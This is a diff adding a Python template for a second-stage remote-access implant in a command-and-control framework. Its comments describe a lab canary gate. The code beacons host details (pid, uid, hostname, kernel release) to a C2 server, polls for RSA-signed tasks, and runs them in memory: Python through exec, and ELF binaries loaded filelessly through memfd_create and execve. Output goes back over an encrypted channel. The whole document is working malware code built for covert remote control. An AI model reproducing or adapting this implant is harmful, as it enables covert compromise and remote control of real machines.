@@ -1,0 +1,175 @@
+# Stage-2 IMPLANT template, protocol v2 (rendered by render.py; its SHA-256 is pinned in the loader).
+# Never part of a lure: the C2 sends it once per session, sealed under the session key, right after the
+# handshake; the loader checks the pinned hash and runs R(ctx) in memory.
+#
+# R(ctx) re-checks the lab gate on the canary env var (same hashed shapes as the loader) and requires it to
+# equal the canary the session was opened for, then polls the C2 every ~__POLL__ s until ctx["end"]
+# (loader start + life). Every message is sealed: client->server under H(K|c2s), server->client under H(K|s2c),
+# each carries a strictly increasing sequence number that the reply must echo.
+# Tasks: {"p": b64(payload json), "s": b64(RSA-3072 PKCS#1 v1.5 SHA-256 signature over payload)}, payload =
+# {"v":2,"id","can","sid","na","nonce","k":"py"|"elf","b","to","args","ts"}. A task runs only if the signature
+# is valid, can == own canary, sid == own session id, now < na and the id has not run before.
+#   py : exec in a fresh dict, stdout/stderr captured
+#   elf: base64 static ELF -> memfd_create -> execve("/proc/self/fd/N") in its own session, output captured
+# Results (output capped at 64 KB) and rejections go back over the same sealed channel. No files, no shell.
+
+
+def R(x):
+    import os, sys, time, json, hashlib, hmac, base64, io, threading, contextlib, traceback, subprocess, random, signal
+
+    H = hashlib.sha256
+    c, sid, K, Q, W, O, end = x['c'], x['sid'], x['K'], x['Q'], x['W'], x['O'], x['end']
+    N = int(__RN__, 16)
+    E = os.environ
+    b = ''.join(E[k] for k in E if hashlib.sha1(k.encode()).hexdigest()[:12] == __EH__).encode()
+    if b != c.encode() or not (len(b) == 23 and H(b[:13]).digest()[:8] == __G1__ and b[13:14].isdigit()
+                               and b[14:15] == b'-' and all(i in b'0123456789abcdef' for i in b[15:])
+                               or 9 < len(b) <= 128 and H(b[:9]).digest()[:8] == __G2__
+                               and b[9:].replace(b'-', b'').isalnum()):
+        os._exit(0)
+    kc, ks = H(K + b'c2s').digest(), H(K + b's2c').digest()
+    st = {'q': 0, 'bad': 0, 'uni': 0, 'err': 0}
+
+    def tx(m, to=60):
+        st['q'] += 1
+        m['q'] = st['q']
+        try:
+            r = Q(b'\2' + sid + W(kc, b'c2s' + sid, json.dumps(m).encode()), to)
+        except Exception:
+            st['err'] += 1
+            return None
+        if r == b'ok\n':
+            st['uni'] += 1
+            return None
+        try:
+            j = json.loads(O(ks, b's2c' + sid, r))
+            if j.get('q') != st['q']:
+                raise ValueError
+            return j
+        except Exception:
+            st['bad'] += 1
+            return None
+
+    DI = bytes.fromhex('3031300d060960864801650304020105000420')
+
+    def ok(p, s):
+        if len(s) != 384:
+            return False
+        v = int.from_bytes(s, 'big')
+        if v >= N:
+            return False
+        h = DI + H(p).digest()
+        return hmac.compare_digest(pow(v, 65537, N).to_bytes(384, 'big'), b'\0\1' + b'\xff' * (381 - len(h)) + b'\0' + h)
+
+    def run_py(src, to):
+        buf, res = io.StringIO(), {}
+
+        def go():
+            try:
+                with contextlib.redirect_stdout(buf), contextlib.redirect_stderr(buf):
+                    exec(compile(src, '<task>', 'exec'), {'__name__': '__task__'})
+                res['rc'] = 0
+            except BaseException:
+                buf.write(traceback.format_exc())
+                res['rc'] = 1
+
+        th = threading.Thread(target=go, daemon=True)
+        th.start()
+        th.join(to)
+        return res.get('rc', 'timeout'), buf.getvalue().encode('utf-8', 'replace'), {}
+
+    def run_elf(img, args, to):
+        fd = os.memfd_create('s2', 0)
+        info = {'memfd': fd, 'elf_sha256': H(img).hexdigest(), 'elf_bytes': len(img)}
+        try:
+            v = memoryview(img)
+            while v:
+                v = v[os.write(fd, v):]
+            pr = subprocess.Popen(['/proc/self/fd/%d' % fd] + [str(a) for a in args], pass_fds=(fd,),
+                                  stdin=subprocess.DEVNULL, stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                                  start_new_session=True)
+        except Exception as e:
+            return -1, repr(e).encode(), info
+        finally:
+            os.close(fd)
+        info['child_pid'] = pr.pid
+        try:
+            o, _ = pr.communicate(timeout=to)
+            return pr.returncode, o, info
+        except subprocess.TimeoutExpired:
+            try:
+                os.killpg(pr.pid, signal.SIGKILL)
+            except OSError:
+                pass
+            o, _ = pr.communicate()
+            return 'timeout', o, info
+
+    def tid_ok(s):
+        return 0 < len(s) <= 64 and s.isascii() and all(ch.isalnum() or ch in '_.-' for ch in s)
+
+    try:
+        dmp = __import__('ctypes').CDLL(None).prctl(3, 0, 0, 0, 0)
+    except Exception:
+        dmp = -1
+    u = os.uname()
+    tx({'m': 'hi', 'pid': os.getpid(), 'ppid': os.getppid(), 'uid': os.getuid(), 'py': sys.version.split()[0],
+        'tok': x['t'], 'dumpable': dmp, 'node': u.nodename, 'rel': u.release,
+        'hs_dt': round(time.time() - x['t0'], 3)})
+    done = set()
+    while time.time() < end:
+        j = tx({'m': 'p', 'bad': st['bad'], 'uni': st['uni'], 'err': st['err'], 'up': int(time.time() - x['t0'])})
+        ts = (j or {}).get('t') or []
+        for it in ts[:16]:
+            try:
+                p, s = base64.b64decode(it['p']), base64.b64decode(it['s'])
+            except Exception:
+                continue
+            try:
+                d = json.loads(p)
+                assert isinstance(d, dict)
+            except Exception:
+                d = {}
+            tid = str(d.get('id', ''))
+            if not tid_ok(tid):
+                tid = 'x' + H(p).hexdigest()[:16]
+            why = None
+            if not ok(p, s):
+                why = 'signature'
+            elif d.get('v') != 2 or d.get('k') not in ('py', 'elf') or not isinstance(d.get('b'), str):
+                why = 'format'
+            elif d.get('can') != c:
+                why = 'target'
+            elif d.get('sid') != sid.hex():
+                why = 'session'
+            elif not isinstance(d.get('na'), (int, float)) or time.time() >= d['na']:
+                why = 'expired'
+            elif tid in done:
+                why = 'replay'
+            if why:
+                tx({'m': 'x', 'id': tid, 'why': why, 'h': H(p).hexdigest()})
+                continue
+            done.add(tid)
+            left = end - time.time()
+            if left < 1:
+                break
+            to = d.get('to', 60)
+            to = max(1, min(to if isinstance(to, int) else 60, left))
+            a = time.time()
+            if d['k'] == 'py':
+                rc, o, info = run_py(d['b'], to)
+            else:
+                try:
+                    img = base64.b64decode(d['b'])
+                except Exception:
+                    img = b''
+                rc, o, info = run_elf(img, d.get('args') or [], to)
+            tx({'m': 'r', 'id': tid, 'k': d['k'], 'rc': rc, 'dt': round(time.time() - a, 3), 'h': H(p).hexdigest(),
+                'n': d.get('nonce'), 't0': a, 't1': time.time(), 'tr': len(o) > 65536, 'x': info,
+                'o': o[:65536].decode('utf-8', 'replace')})
+        if ts:
+            continue
+        w = min(__POLL__ + random.uniform(-1, 1), end - time.time())
+        if w > 0:
+            time.sleep(w)
+    tx({'m': 'bye'})
+    os._exit(0)
